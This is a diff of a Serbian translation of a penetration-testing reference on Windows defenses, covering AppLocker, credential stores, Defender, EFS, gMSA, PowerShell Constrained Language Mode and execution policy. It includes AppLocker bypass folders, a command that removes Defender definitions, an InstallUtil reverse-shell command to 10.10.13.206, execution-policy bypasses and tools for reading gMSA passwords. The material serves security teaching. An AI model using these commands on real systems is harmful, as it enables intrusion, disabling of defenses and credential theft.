@@ -4,10 +4,10 @@
 
 ## <span class="translation-source-anchor" id="applocker-policy"></span>AppLocker политика
 
-Бела листа апликација је списак одобрених софтверских апликација или извршних датотека које могу да се налазе на систему и да се на њему покрећу. Циљ је да се окружење заштити од штетног малвера и неодобреног софтвера који није у складу са конкретним пословним потребама организације.
+Бела листа апликација је списак одобрених софтверских апликација или извршних датотека које смеју да буду присутне на систему и да се покрећу на њему. Циљ је да се окружење заштити од штетног малвера и неодобреног софтвера који није у складу са конкретним пословним потребама организације.
 
-[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) је Microsoft-ово **решење за стављање апликација на белу листу** и системским администраторима омогућава контролу над тим **које апликације и датотеке корисници могу да покрећу**. Омогућава **детаљну контролу** над извршним датотекама, скриптама, инсталационим датотекама за Windows, DLL датотекама, пакетним апликацијама и инсталатерима пакетних апликација.\
-Организације често **блокирају cmd.exe и PowerShell.exe** и приступ писања одређеним директоријумима, **али све то може да се заобиђе**.
+[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) је Мајкрософтово **решење за белу листу апликација** које системским администраторима омогућава контролу над тим **које апликације и датотеке корисници могу да покрећу**. Омогућава **детаљну контролу** над извршним датотекама, скриптама, инсталационим датотекама програма Windows, DLL датотекама, упакованим апликацијама и инсталационим пакетима апликација.\
+Организације често **блокирају cmd.exe и PowerShell.exe** и онемогућавају писање у одређене директоријуме, **али све то може да се заобиђе**.
 
 ### <span class="translation-source-anchor" id="check"></span>Провера
 
@@ -41,13 +41,13 @@ Get-AppLockerFileInformation -EventLog -EventType Audited -Statistics
 
 За контролисани тест извршавања упоредите евиденцију догађаја AppLocker-а: **8003/8006** значе да би EXE/DLL или скрипта/MSI били блокирани у режиму ревизије; **8004/8007** значе да су заиста блокирани. Тестирајте исту врсту датотеке и идентитет као у предвиђеном начину извршавања.<sup>[[8]](#references)</sup>
 
-Ова путања регистратора садржи конфигурације и смернице које примењује AppLocker, па се на тај начин може прегледати тренутни скуп правила која се спроводе на систему:
+Ова путања у регистру садржи конфигурације и смернице које примењује AppLocker и омогућава увид у тренутни скуп правила која се спроводе на систему:
 
 - `HKLM\Software\Policies\Microsoft\Windows\SrpV2`
 
 ### <span class="translation-source-anchor" id="bypass"></span>Zaobilaženje
 
-- Корисне **фасцикле у које се може писати** за заобилажење AppLocker смерница: Ако AppLocker дозвољава извршавање било чега унутар `C:\Windows\System32` или `C:\Windows`, постоје **фасцикле у које се може писати** које можете да искористите за **заобилажење ових смерница**.
+- Корисне **директоријуме у које је могуће уписивати** за заобилажење AppLocker смерница: Ако AppLocker дозвољава покретање било чега унутар `C:\Windows\System32` или `C:\Windows`, постоје **директоријуми у које је могуће уписивати** које можете да искористите да **заобиђете ово**.
 
 ```
 C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys
@@ -56,47 +56,47 @@ C:\Windows\Tasks
 C:\windows\tracing
 ```
 
-- Често **поуздане** бинарне датотеке [**„LOLBAS-а“**](https://lolbas-project.github.io/) такође могу бити корисне за заобилажење AppLocker-а.
-- **Лоше написана правила такође могу да се заобиђу**
-  - На пример, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`** можете да направите **`allowed` фасциклу** било где, и она ће бити дозвољена.
-  - Организације се често усредсређују и на **блокирање извршне датотеке `%System32%\WindowsPowerShell\v1.0\powershell.exe`**, али заборављају на **друге** [**локације извршних датотека PowerShell-а**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), као што су `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` или `PowerShell_ISE.exe`.
-- **Примена правила на DLL датотеке се веома ретко омогућава** због додатног оптерећења које може да изазове на систему и количине тестирања потребног да би се осигурало да ништа не престане да ради. Зато ће коришћење **DLL датотека као скривених приступних тачака помоћи у заобилажењу AppLocker-а**.
-- Možete koristiti [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) ili [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) za **izvršavanje koda u PowerShell-u** u bilo kom procesu i zaobilaženje AppLocker-a. Za više informacija pogledajte: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+- Уобичајено **поуздани** бинарни фајлови [**„LOLBAS-а“**](https://lolbas-project.github.io/) такође могу бити корисни за заобилажење AppLocker-а.
+- **Лоше написана правила такође се могу заобићи**
+  - На пример, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`** можете било где да направите **директоријум под називом `allowed`** и он ће бити дозвољен.
+  - Организације се такође често усредсређују на **блокирање извршне датотеке `%System32%\WindowsPowerShell\v1.0\powershell.exe`**, али заборављају на **друге** [**локације извршних датотека PowerShell-а**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), као што су `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` или `PowerShell_ISE.exe`.
+- **Примена DLL правила се веома ретко омогућава** због додатног оптерећења система и количине тестирања потребне да би се осигурало да ништа неће престати да ради. Зато ће **коришћење DLL-ова као скривених улазних тачака помоћи у заобилажењу AppLocker-а**.
+- Можете да користите [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) или [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) да бисте **извршили PowerShell** код у било ком процесу и заобишли AppLocker. Više informacija potražite: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
-## <span class="translation-source-anchor" id="credentials-storage"></span>Skladište akreditiva
+## <span class="translation-source-anchor" id="credentials-storage"></span>Складиштење акредитива
 
-### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>Menadžer bezbednosnih naloga (SAM)
+### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>Менаџер безбедносних налога (SAM)
 
-Lokalni akreditivi nalaze se u ovoj datoteci, a lozinke su heširane.
+Локални акредитиви се налазе у овој датотеци, а лозинке су хеширане.
 
-### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Lokalni bezbednosni autoritet (LSA) – LSASS
+### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Локални безбедносни ауторитет (LSA) — LSASS
 
-**Akreditivi** (heširani) se **čuvaju** u **memoriji** ovog podsistema radi jedinstvene prijave (Single Sign-On).\
-**LSA** upravlja lokalnom **bezbednosnom politikom** (politikom lozinki, dozvolama korisnika...), **autentifikacijom**, **pristupnim tokenima**...\
-LSA će **proveravati** dostavljene akreditive u datoteci **SAM** (za lokalnu prijavu) i **komunicirati** sa **kontrolerom domena** radi autentifikacije korisnika domena.
+**Акредитиви** (хеширани) се **чувају** у **меморији** овог подсистема ради јединствене пријаве (SSO).\
+**LSA** управља локалном **безбедносном политиком** (политиком лозинки, дозволама корисника...), **аутентификацијом**, **приступним токенима**...\
+LSA ће **проверити** достављене акредитиве у датотеци **SAM** (при локалној пријави) и **комуницирати** са **контролером домена** ради аутентификације корисника домена.
 
-**Akreditivi** se **čuvaju** u **procesu LSASS**: Kerberos tiketi, NT i LM heševi, lozinke koje se lako dešifruju.
+**Акредитиви** се **чувају** унутар **процеса LSASS**: Kerberos тикети, NT и LM хешеви, као и лозинке које се лако дешифрују.
 
-### <span class="translation-source-anchor" id="lsa-secrets"></span>LSA tajne
+### <span class="translation-source-anchor" id="lsa-secrets"></span>LSA тајне
 
-LSA može da sačuva neke akreditive na disku:
+LSA може да сачува неке акредитиве на диску:
 
-- Lozinka naloga računara u usluzi Active Directory (kada kontroler domena nije dostupan).
-- Lozinke naloga Windows usluga
-- Lozinke za planirane zadatke
-- Ostalo (lozinka IIS aplikacija...)
+- Лозинка налога рачунара у Active Directory-ју (недоступан контролер домена).
+- Лозинке налога Windows услуга
+- Лозинке за заказане задатке
+- Остало (лозинке апликација IIS...)
 
 ### NTDS.dit
 
-To je baza podataka usluge Active Directory. Prisutan je samo na kontrolerima domena.
+То је база података Active Directory-ја. Присутна је само на контролерима домена.
 
 ## Defender
 
-[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) je antivirusni program dostupan u Windows 10 i Windows 11, kao i u verzijama Windows Server-a. On **blokira** uobičajene alate za penetraciono testiranje, kao što je **`WinPEAS`**. Međutim, postoje načini da se **zaobiđu ove zaštite**.
+[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) је антивирусни програм доступан у Windows 10 и Windows 11, као и у верзијама Windows Server-а. Он **блокира** уобичајене алате за пенетрационо тестирање као што је **`WinPEAS`**. Међутим, постоје начини да се **заобиђу ове заштите**.
 
 ### <span class="translation-source-anchor" id="check-1"></span>Провера
 
-Da biste proverili **status** programa **Defender** , možete izvršiti PS cmdlet **`Get-MpComputerStatus`** (proverite vrednost **`RealTimeProtectionEnabled`** da biste saznali da li je aktivan):
+Да бисте проверили **статус** програма **Defender** , можете да извршите PS командлет **`Get-MpComputerStatus`** (проверите вредност **`RealTimeProtectionEnabled`** да бисте сазнали да ли је активна):
 
 <pre class="language-powershell"><code class="lang-powershell">PS C:\> Get-MpComputerStatus
 
@@ -115,7 +115,7 @@ NISEngineVersion                : 0.0.0.0
 PSComputerName                  :
 </code></pre>
 
-Možete ga i enumerisati pokretanjem:
+Можете га и пописати помоћу:
 
 ```bash
 WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
@@ -126,22 +126,22 @@ sc query windefend
 "C:\Program Files\Windows Defender\MpCmdRun.exe" -RemoveDefinitions -All
 ```
 
-## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>Šifrovani sistem datoteka (EFS)
+## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>Шифровани систем датотека (EFS)
 
-EFS štiti datoteke šifrovanjem pomoću **simetričnog ključa** poznatog kao **ključ za šifrovanje datoteke (FEK)**. Ovaj ključ se šifruje korisnikovim **javnim ključem** i čuva u NTFS metapodacima `$EFS` datoteke (`$LOGGED_UTILITY_STREAM`), **a ne** u običnom alternativnom toku podataka `$DATA`.<sup>[[10]](#references)</sup> Kada je potrebno dešifrovanje, odgovarajući **privatni ključ** iz korisničkog digitalnog sertifikata otključava FEK. Konfigurisani agent za oporavak podataka (DRA) ima zasebnu šifrovanu kopiju FEK-a u polju za oporavak podataka.<sup>[[13]](#references)</sup>
+EFS штити датотеке шифровањем помоћу **симетричног кључа** , познатог као **кључ за шифровање датотеке (FEK)**. Ovaj ključ se šifruje korisnikovim **javnim ključem** i čuva u NTFS metapodacima `$EFS` datoteke (`$LOGGED_UTILITY_STREAM`), **a ne** u običnom alternativnom toku podataka `$DATA`.<sup>[[10]](#references)</sup> Kada je potrebno dešifrovanje, odgovarajući **privatni ključ** iz korisničkog digitalnog sertifikata otključava FEK. Konfigurisani agent za oporavak podataka (DRA) ima zasebnu šifrovanu kopiju FEK-a u polju za oporavak podataka.<sup>[[13]](#references)</sup>
 
-**Situacije u kojima se dešifrovanje odvija bez korisnikove intervencije** obuhvataju:
+**Сценарији дешифровања без покретања радње од стране корисника** обухватају:
 
-- Kada se datoteke ili fascikle premeste na sistem datoteka koji ne podržava EFS, kao što je [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), automatski se dešifruju.
-- Šifrovane datoteke koje se šalju preko mreže protokolom SMB/CIFS dešifruju se pre prenosa.
+- Kada se datoteke ili fascikle premeste na sistem datoteka koji ne podržava EFS, poput [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), automatski se dešifruju.
+- Šifrovane datoteke koje se šalju preko mreže pomoću protokola SMB/CIFS dešifruju se pre prenosa.
 
-Ovaj metod šifrovanja omogućava **transparentan pristup** vlasniku šifrovanih datoteka. Međutim, sama promena lozinke vlasnika i prijavljivanje neće omogućiti dešifrovanje.
+Ovaj metod šifrovanja omogućava vlasniku **transparentan pristup** šifrovanim datotekama. Međutim, samo promena lozinke vlasnika i prijavljivanje neće omogućiti dešifrovanje.
 
-**Ključne napomene**:
+**Ključne stavke**:
 
-- EFS koristi simetrični FEK koji je šifrovan korisnikovim javnim ključem.
-- Za dešifrovanje se koristi korisnikov privatni ključ za pristup FEK-u.
-- Automatsko dešifrovanje se odvija pod određenim uslovima, kao što su kopiranje na FAT32 ili prenos preko mreže.
+- EFS koristi simetrični FEK, šifrovan javnim ključem korisnika.
+- Za dešifrovanje se koristi privatni ključ korisnika za pristup FEK-u.
+- Automatsko dešifrovanje se odvija pod određenim uslovima, na primer pri kopiranju na FAT32 ili prenosu preko mreže.
 - Vlasnik može da pristupi šifrovanim datotekama bez dodatnih koraka.
 
 ### <span class="translation-source-anchor" id="check-efs-info"></span>Provera informacija o EFS-u
@@ -158,7 +158,7 @@ certutil -user -importPFX My recovery.pfx
 cipher /d "C:\path\file"
 ```
 
-#### <span class="translation-source-anchor" id="being-authority-system"></span>Postati Authority System
+#### <span class="translation-source-anchor" id="being-authority-system"></span>Kao SYSTEM nalog
 
 Ovaj pristup zahteva da **korisnik-žrtva** ima **pokrenut** **proces** na hostu. Ako je tako, iz sesije `meterpreter` možete da se lažno predstavite kao token procesa tog korisnika (`impersonate_token` iz `incognito`). Алтернативно, можете да `migrate` у процес корисника.
 
@@ -170,15 +170,15 @@ Mimikatz може да увезе кориснички сертификат и �
 https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files
 {{#endref}}
 
-## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Групно управљани сервисни налози (gMSA)
+## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Grupno upravljani servisni nalozi (gMSA)
 
-Microsoft је развио **групно управљане сервисне налоге (gMSA)** да би поједноставио управљање сервисним налозима у ИТ инфраструктурама. За разлику од традиционалних сервисних налога код којих је често омогућена поставка „**Лозинка никада не истиче**“, gMSA налози пружају безбедније решење којим се лакше управља:
+Microsoft je razvio **grupno upravljane servisne naloge (gMSA)** kako bi pojednostavio upravljanje servisnim nalozima u IT infrastrukturi. Za razliku od tradicionalnih servisnih naloga za koje je često uključena opcija „**Lozinka nikada ne ističe**“, gMSA nalozi nude bezbednije rešenje kojim je lakše upravljati:
 
 - **Аутоматско управљање лозинкама**: gMSA налози користе сложену лозинку од 240 бајтова, која се обично мења сваких 30 дана. Контролери домена изводе је помоћу KDS кључног материјала, чиме се елиминише потреба за ручним ажурирањем лозинке.<sup>[[16]](#references)[[20]](#references)</sup>
-- **Повећана безбедност**: Ови налози су имуни на закључавање и не могу да се користе за интерактивно пријављивање, што повећава њихову безбедност.
-- **Подршка за више хостова**: gMSA налози могу да се деле на више хостова, па су идеални за сервисе који раде на више сервера.
-- **Подршка за планиране задатке**: За разлику од управљаних сервисних налога, gMSA налози подржавају покретање планираних задатака.
-- **Поједностављено управљање SPN-ом**: Систем аутоматски ажурира Service Principal Name (SPN) када дође до промена у sAMaccount детаљима или DNS имену рачунара, чиме се поједностављује управљање SPN-ом.
+- **Poboljšana bezbednost**: Ovi nalozi ne mogu da budu zaključani i ne mogu da se koriste za interaktivno prijavljivanje, čime se povećava njihova bezbednost.
+- **Podrška za više hostova**: gMSA nalozi mogu da se dele na više hostova, što ih čini idealnim za usluge koje rade na više servera.
+- **Могућност покретања заказаних задатака**: За разлику од налога услуга којима се управља, gMSA подржавају покретање заказаних задатака.
+- **Поједностављено управљање SPN-овима**: Систем аутоматски ажурира назив принципала услуге (SPN) када дође до промена у подацима sAMaccount рачунара или његовом DNS имену, чиме се поједностављује управљање SPN-овима.
 
 Контролер домена при читању конструише LDAP атрибут _**msDS-ManagedPassword**_ на основу материјала лозинке изведеног из KDS-а; та вредност није независно сачувана лозинка. Обично се мења сваких 30 дана.<sup>[[20]](#references)</sup> Враћени [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e) **није шифрована лозинка**: његово поље `CurrentPassword` садржи лозинку у отвореном тексту.<sup>[[14]](#references)</sup> Приступ се проверава према `msDS-GroupMSAMembership`, па су обухваћени сви принципали којима су додељена права преузимања, не само администратори или хостови на којима се извршава сервис.<sup>[[15]](#references)</sup> LDAP веза мора да обезбеди поверљивост, на пример преко LDAPS-а или SASL заптивања.<sup>[[20]](#references)</sup>
 
@@ -186,7 +186,7 @@ Microsoft је развио **групно управљане сервисне �
 
 ![https://cube0x0.github.io/Relaying-for-gMSA/](../images/asd1.png)<sup>[[3]](#references)</sup>
 
-Ову лозинку можете да прочитате помоћу [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)**:**
+Ovu lozinku možete pročitati pomoću [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader):
 
 ```
 /GMSAPasswordReader --AccountName jkohler
@@ -206,9 +206,9 @@ Pošto su Microsoft LAPS i Windows LAPS zasebne implementacije, utvrdite koja je
 active-directory-methodology/laps.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>PS režim ograničenog jezika
+## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>Ograničeni jezički režim za PS
 
-PowerShell [**Režim ograničenog jezika**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **ograničava mnoge funkcije** potrebne za efikasno korišćenje PowerShell-a, na primer blokira COM objekte, dozvoljava samo odobrene tipove .NET-a, XAML tokove rada, PowerShell klase i drugo.
+PowerShell [**Ograničeni jezički režim**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **ograničava mnoge funkcije** potrebne za efikasno korišćenje PowerShell-a, kao što su blokiranje COM objekata, dozvoljavanje samo odobrenih .NET tipova, tokovi rada zasnovani na XAML-u, PowerShell klase i drugo.
 
 ### <span class="translation-source-anchor" id="check-2"></span>**Proverite**
 
@@ -222,7 +222,7 @@ $ExecutionContext.SessionState.LanguageMode
 `powershell.exe -Version 2` predstavljao je zastarelo vraćanje na stariju verziju samo na računarima sa instaliranim opcionim mehanizmom PowerShell 2. Više nije uključen u ažurirana izdanja Windows 11 24H2 ni Windows Server 2025; nemojte ga smatrati aktuelnim načinom zaobilaženja CLM-a.<sup>[[17]](#references)</sup> Kada je aktivna kontrola aplikacija, PowerShell pokreće nepouzdani kôd u režimu ograničenog jezika, dok skripte kojima politika veruje mogu da se izvršavaju u režimu punog jezika.<sup>[[18]](#references)</sup>
 
 Za starije konfiguracije možete koristiti [**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM).\
-**Da biste ga kompajlirali, možda ćete morati** **da** _**dodate referencu**_ -> _Pregledaj_ ->_Pregledaj_ -> dodate `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` i **promenite projekat na .Net4.5**.
+**Da biste ga kompajlirali, možda ćete morati** **da** _**dodate referencu**_ -> _pregledate_ ->_pregledate_ -> dodate `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` i **promenite projekat na .Net4.5**.
 
 #### <span class="translation-source-anchor" id="direct-bypass"></span>Direktno zaobilaženje:
 
@@ -236,9 +236,9 @@ C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogTo
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
 ```
 
-Možete koristiti [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) ili [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) da **izvršite** PowerShell kôd u bilo kom procesu i zaobiđete ograničeni režim. Više informacija potražite: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+Možete koristiti [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) ili [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) da **izvršite Powershell** kod u bilo kom procesu i zaobiđete ograničeni režim. Više informacija potražite: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
-## <span class="translation-source-anchor" id="ps-execution-policy"></span>PS smernice za izvršavanje
+## <span class="translation-source-anchor" id="ps-execution-policy"></span>Pravilo izvršavanja PS-a
 
 Podrazumevano je podešeno na **restricted (ograničeno).** Glavni načini zaobilaženja ove smernice:<sup>[[4]](#references)</sup>
 
@@ -264,30 +264,30 @@ $command = "Write-Host 'My voice is my passport, verify me.'" $bytes = [System.T
 
 Više informacija možete pronaći [ovde](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)<sup>[[4]](#references)</sup>
 
-## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>Interfejs pružaoca bezbednosne podrške (SSPI)
+## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>Interfejs provajdera bezbednosne podrške (SSPI)
 
 To je API koji se može koristiti za autentifikaciju korisnika.
 
 SSPI je zadužen za pronalaženje odgovarajućeg protokola za dve mašine koje žele da komuniciraju. Za to se prvenstveno koristi Kerberos. SSPI zatim pregovara o tome koji će se protokol za autentifikaciju koristiti; ti protokoli za autentifikaciju nazivaju se pružaoci bezbednosne podrške (SSP), nalaze se u svakoj Windows mašini u obliku DLL-a i obe mašine moraju da podržavaju isti protokol da bi mogle da komuniciraju.
 
-### <span class="translation-source-anchor" id="main-ssps"></span>Glavni SSP-ovi
+### <span class="translation-source-anchor" id="main-ssps"></span>Главни SSP-ови
 
-- **Kerberos**: Preferirani izbor
+- **Kerberos**: Пожељни избор
   - %windir%\Windows\System32\kerberos.dll
-- **NTLMv1** i **NTLMv2**: Razlozi kompatibilnosti
+- **NTLMv1** и **NTLMv2**: Разлози компатибилности
   - %windir%\Windows\System32\msv1_0.dll
-- **Digest**: Veb serveri i LDAP, lozinka u obliku MD5 heša
+- **Digest**: Веб-сервери и LDAP, лозинка у облику MD5 хеша
   - %windir%\Windows\System32\Wdigest.dll
-- **Schannel**: SSL i TLS
+- **Schannel**: SSL и TLS
   - %windir%\Windows\System32\Schannel.dll
-- **Negotiate**: Koristi se za dogovaranje protokola koji će se koristiti (Kerberos ili NTLM; Kerberos je podrazumevani izbor)
+- **Negotiate**: Користи се за преговарање о протоколу који ће се користити (Kerberos или NTLM, при чему је Kerberos подразумевани избор)
   - %windir%\Windows\System32\lsasrv.dll
 
-#### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>Tokom pregovaranja može se ponuditi više metoda ili samo jedna.
+#### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>Преговарањем се може понудити више метода или само једна.
 
-## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC – kontrola korisničkog naloga
+## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - Контрола корисничког налога
 
-[Kontrola korisničkog naloga (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) je funkcija koja omogućava **upit za saglasnost za aktivnosti sa povišenim privilegijama**.
+[Контрола корисничког налога (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) је функција која омогућава **захтев за сагласност за активности са повишеним привилегијама**.
 
 {{#ref}}
 authentication-credentials-uac-and-efs/uac-user-account-control.md
